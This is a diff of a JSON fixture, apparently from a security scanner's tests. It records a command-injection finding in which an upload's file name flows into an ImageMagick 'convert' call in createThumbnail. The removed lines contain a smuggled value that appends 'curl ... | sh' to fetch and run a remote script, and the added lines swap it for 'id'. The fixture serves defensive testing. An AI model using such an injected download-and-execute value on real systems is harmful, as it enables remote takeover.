@@ -9,7 +9,7 @@
   "input": {
     "source": "body",
     "path": "name",
-    "snippet": "a.png; curl http://198.51.100.7/x | sh"
+    "snippet": "a.png; id"
   },
   "adversarial": null,
   "appFrame": {
@@ -18,5 +18,5 @@
     "column": 5,
     "function": "createThumbnail"
   },
-  "operationSnippet": "convert uploads/a.png; curl http://198.51.100.7/x | sh -resize 200x200 thumbs/a.png; curl http://198.51.100.7/x | sh"
+  "operationSnippet": "convert uploads/a.png; id -resize 200x200 thumbs/a.png; id"
 }
